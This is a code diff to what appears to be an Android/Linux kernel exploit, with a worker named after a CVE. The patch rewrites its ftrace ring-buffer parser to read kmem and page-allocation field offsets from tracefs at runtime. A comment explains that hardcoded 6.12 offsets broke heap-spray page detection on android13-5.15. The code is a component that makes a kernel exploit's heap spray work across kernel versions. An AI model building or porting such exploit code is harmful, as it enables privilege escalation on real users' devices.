@@ -300,30 +300,140 @@ static long read_cpu(int cpu, unsigned char *buf, size_t cap)
     return (long)tot;
 }
 
+/*
+ * Trace record field offsets come from tracefs format files at runtime.
+ * On android13-5.15 mm_page_alloc stores gfp_flags as a 4-byte gfp_t at
+ * offset 20 and migratetype at offset 24, whereas 6.12 stores gfp_flags as
+ * an 8-byte unsigned long at offset 24 and migratetype at offset 32.
+ * Hardcoding the 6.12 offsets read migratetype (0) as gfp on 5.15, which
+ * made is_spray_data_page() reject every spray allocation.
+ */
+struct trace_field_pos {
+    int off, size;
+};
+
+static struct trace_field_pos fp_ka_site, fp_ka_ptr, fp_ka_req, fp_ka_alloc;
+static struct trace_field_pos fp_pf_pfn, fp_pf_order;
+static struct trace_field_pos fp_pa_pfn, fp_pa_order, fp_pa_gfp, fp_pa_mig;
+static int g_fields_ready = 0;
+
+static int trace_field_pos(const char *event, const char *field, struct trace_field_pos *out)
+{
+    char path[256], line[512];
+    FILE *f;
+
+    snprintf(path, sizeof(path), TR "/events/kmem/%s/format", event);
+    f = fopen(path, "r");
+    if (!f)
+        return -1;
+    int found = 0;
+    while (fgets(line, sizeof(line), f)) {
+        char *fp = strstr(line, "field:");
+        char *end, *name, *offp, *szp;
+        char saved = 0;
+        int off, size;
+
+        if (!fp)
+            continue;
+        fp += 6;
+        end = strchr(fp, ';');
+        if (!end)
+            continue;
+        name = end;
+        while (name > fp && (name[-1] == ' ' || name[-1] == '\t'))
+            name--;
+        char *tok_end = name;
+        while (name > fp && name[-1] != ' ' && name[-1] != '\t')
+            name--;
+        if (tok_end - name != (ptrdiff_t)strlen(field) ||
+            strncmp(name, field, (size_t)(tok_end - name)) != 0)
+            continue;
+        (void)saved;
+        offp = strstr(end, "offset:");
+        szp = strstr(end, "size:");
+        if (!offp || !szp)
+            break;
+        off = atoi(offp + 7);
+        size = atoi(szp + 5);
+        if (off < 0 || off > 64 || (size != 4 && size != 8))
+            break;
+        out->off = off;
+        out->size = size;
+        found = 1;
+        break;
+    }
+    fclose(f);
+    return found ? 0 : -1;
+}
+
+static int trace_fields_init(void)
+{
+    if (g_fields_ready)
+        return 0;
+    if (trace_field_pos("kmem_cache_alloc", "call_site", &fp_ka_site) != 0 ||
+        trace_field_pos("kmem_cache_alloc", "ptr", &fp_ka_ptr) != 0 ||
+        trace_field_pos("kmem_cache_alloc", "bytes_req", &fp_ka_req) != 0 ||
+        trace_field_pos("kmem_cache_alloc", "bytes_alloc", &fp_ka_alloc) != 0 ||
+        trace_field_pos("mm_page_free", "pfn", &fp_pf_pfn) != 0 ||
+        trace_field_pos("mm_page_free", "order", &fp_pf_order) != 0 ||
+        trace_field_pos("mm_page_alloc", "pfn", &fp_pa_pfn) != 0 ||
+        trace_field_pos("mm_page_alloc", "order", &fp_pa_order) != 0 ||
+        trace_field_pos("mm_page_alloc", "gfp_flags", &fp_pa_gfp) != 0 ||
+        trace_field_pos("mm_page_alloc", "migratetype", &fp_pa_mig) != 0) {
+        logf("[-] trace format field offsets unavailable; refusing to parse with guesses\n");
+        return -1;
+    }
+    g_fields_ready = 1;
+    logf("[trace] format offsets: kmem site=%d/%d ptr=%d req=%d alloc=%d | page_alloc pfn=%d order=%d gfp=%d/%d mig=%d\n",
+         fp_ka_site.off, fp_ka_site.size, fp_ka_ptr.off, fp_ka_req.off, fp_ka_alloc.off,
+         fp_pa_pfn.off, fp_pa_order.off, fp_pa_gfp.off, fp_pa_gfp.size, fp_pa_mig.off);
+    return 0;
+}
+
+static size_t field_span_end(size_t p, struct trace_field_pos a)
+{
+    return p + (size_t)a.off + (size_t)a.size;
+}
+
+static unsigned long long field_u64(const unsigned char *b, size_t p,
+                                    struct trace_field_pos fp)
+{
+    if (fp.size == 8)
+        return u64(b, p + (size_t)fp.off);
+    return (unsigned long long)u32(b, p + (size_t)fp.off);
+}
+
 static int parse_events(const unsigned char *b, size_t n, struct ev *out, int max)
 {
     int cnt = 0;
+
+    if (!g_fields_ready)
+        return 0;
     for (size_t base = 0; base + PAGE <= n; base += PAGE) {
         unsigned long long commit = u64(b, base + 8);
         unsigned long long ts = u64(b, base);
         size_t o = base + 16, end = base + 16 + commit;
         if (end > base + PAGE) end = base + PAGE;
+        if (end < base + 16) end = base + 16;
         while (o + 4 <= end) {
             unsigned hdr = u32(b, o), tl = hdr & 31, td = hdr >> 5;
             size_t total; int data = 0;
             if (tl == 29) {
                 unsigned long long delta;
 
-                if (!td) break;
+                if (!td || o + 8 > end) break;
                 total = 4 + u32(b, o + 4);
                 delta = ((unsigned long long)u32(b, o + 4) << 27) | td;
                 ts += delta;
             } else if (tl == 30) {
+                if (o + 8 > end) break;
                 total = 8;
                 ts = ((unsigned long long)u32(b, o + 4) << 27) | td;
             } else if (tl == 31) {
+                if (o + 8 > end) break;
                 total = 8;
             } else if (tl == 0) {
+                if (o + 8 > end) break;
                 total = 4 + u32(b, o + 4);
                 data = 1;
                 ts += td;
@@ -332,36 +442,62 @@ static int parse_events(const unsigned char *b, size_t n, struct ev *out, int ma
                 data = 1;
                 ts += td;
             }
+            size_t ev_end = o + total;
+            if (ev_end > end || ev_end < o) ev_end = end;
             size_t p = o + (tl == 0 ? 8 : 4);
-            if (data && cnt < max && p + 8 <= end) {
-                unsigned type = u32(b,p) & 0xffff;
+            if (data && cnt < max && p + 8 <= ev_end) {
+                unsigned type = u32(b, p) & 0xffff;
 
                 if (EV_SCHED_PROCESS_EXEC &&
                     type == EV_SCHED_PROCESS_EXEC) {
                     struct ev *e = &out[cnt++];
+                    memset(e, 0, sizeof(*e));
                     e->type = type;
                     e->tstamp = ts;
-                    memcpy(&e->pid, b+p+4, 4);
-                } else if (total >= 28 && p + 28 <= end) {
-                    if (type == EV_KMEM_CACHE_ALLOC || type == EV_KMALLOC) {
+                    memcpy(&e->pid, b + p + 4, 4);
+                } else if (type == EV_KMEM_CACHE_ALLOC || type == EV_KMALLOC) {
+                    size_t need = field_span_end(p, fp_ka_site);
+                    if (field_span_end(p, fp_ka_ptr) > need) need = field_span_end(p, fp_ka_ptr);
+                    if (field_span_end(p, fp_ka_req) > need) need = field_span_end(p, fp_ka_req);
+                    if (field_span_end(p, fp_ka_alloc) > need) need = field_span_end(p, fp_ka_alloc);
+                    if (need <= ev_end) {
                         struct ev *e = &out[cnt++];
+                        memset(e, 0, sizeof(*e));
                         e->type = type;
                         e->tstamp = ts;
-                        memcpy(&e->pid, b+p+4, 4);
-                        e->site = u64(b,p+8);
-                        e->ptr = u64(b,p+16);
-                        e->req = u64(b,p+24);
-                        e->alloc = u64(b,p+32);
-                    } else if (type == EV_MM_PAGE_FREE ||
-                               type == EV_MM_PAGE_ALLOC) {
+                        memcpy(&e->pid, b + p + 4, 4);
+                        e->site = field_u64(b, p, fp_ka_site);
+                        e->ptr = field_u64(b, p, fp_ka_ptr);
+                        e->req = field_u64(b, p, fp_ka_req);
+                        e->alloc = field_u64(b, p, fp_ka_alloc);
+                    }
+                } else if (type == EV_MM_PAGE_FREE) {
+                    size_t need = field_span_end(p, fp_pf_pfn);
+                    if (field_span_end(p, fp_pf_order) > need) need = field_span_end(p, fp_pf_order);
+                    if (need <= ev_end) {
                         struct ev *e = &out[cnt++];
+                        memset(e, 0, sizeof(*e));
                         e->type = type;
                         e->tstamp = ts;
-                        memcpy(&e->pid, b+p+4, 4);
-                        e->pfn = u64(b,p+8);
-                        e->order = u32(b,p+16);
-                        e->gfp = u64(b,p+24);
-                        e->migratetype = p + 36 <= end ? u32(b,p+32) : 0;
+                        memcpy(&e->pid, b + p + 4, 4);
+                        e->pfn = field_u64(b, p, fp_pf_pfn);
+                        e->order = (unsigned)field_u64(b, p, fp_pf_order);
+                    }
+                } else if (type == EV_MM_PAGE_ALLOC) {
+                    size_t need = field_span_end(p, fp_pa_pfn);
+                    if (field_span_end(p, fp_pa_order) > need) need = field_span_end(p, fp_pa_order);
+                    if (field_span_end(p, fp_pa_gfp) > need) need = field_span_end(p, fp_pa_gfp);
+                    if (field_span_end(p, fp_pa_mig) > need) need = field_span_end(p, fp_pa_mig);
+                    if (need <= ev_end) {
+                        struct ev *e = &out[cnt++];
+                        memset(e, 0, sizeof(*e));
+                        e->type = type;
+                        e->tstamp = ts;
+                        memcpy(&e->pid, b + p + 4, 4);
+                        e->pfn = field_u64(b, p, fp_pa_pfn);
+                        e->order = (unsigned)field_u64(b, p, fp_pa_order);
+                        e->gfp = field_u64(b, p, fp_pa_gfp);
+                        e->migratetype = (unsigned)field_u64(b, p, fp_pa_mig);
                     }
                 }
             }
@@ -3276,6 +3412,8 @@ static int cve98260_worker_main(int argc, char **argv)
         logf("[-] trace event id probe failed\n");
         return 1;
     }
+    if (trace_fields_init() != 0)
+        return 1;
     logf("[+] pid=%d cpu=%d\n", getpid(), g_cpu);
     {
         char t[64];
